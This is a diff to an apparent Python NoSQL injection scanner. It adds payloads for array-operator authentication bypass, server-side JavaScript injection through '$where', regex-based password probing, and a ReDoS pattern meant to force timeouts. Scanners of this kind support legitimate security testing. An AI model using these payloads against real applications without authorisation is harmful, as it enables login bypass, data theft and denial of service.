@@ -30,6 +30,14 @@ class NoSQLScanner:
         {'payload': '"; return true; var dummy="', 'type': 'String', 'description': 'JavaScript code injection'},
         {'payload': "' || '1'=='1", 'type': 'String', 'description': 'Logic bypass'},
         {'payload': '{"$regex": ".*"}', 'type': 'JSON', 'description': 'Regex match all'},
+        # ADVANCED: Array injection para auth bypass
+        {'payload': '[$ne]=admin', 'type': 'Array', 'description': 'Array injection - auth bypass', 'parameter_suffix': True},
+        {'payload': '{"$nin":[""]}', 'type': 'JSON', 'description': 'Not in array bypass'},
+        # ADVANCED: SSJI (Server-Side JavaScript Injection)
+        {'payload': '{"$where": "function() { return this.username == \'admin\' || \'1\'==\'1\' }"}', 'type': 'JSON', 'description': 'SSJI - Always true'},
+        {'payload': "admin' && this.password.match(/^a/)//", 'type': 'String', 'description': 'JavaScript regex injection'},
+        # ADVANCED: ReDoS attack
+        {'payload': '{"$regex": "(a+)+$"}', 'type': 'JSON', 'description': 'ReDoS attack', 'expects_timeout': True},
     ]
 
     # Redis injection payloads
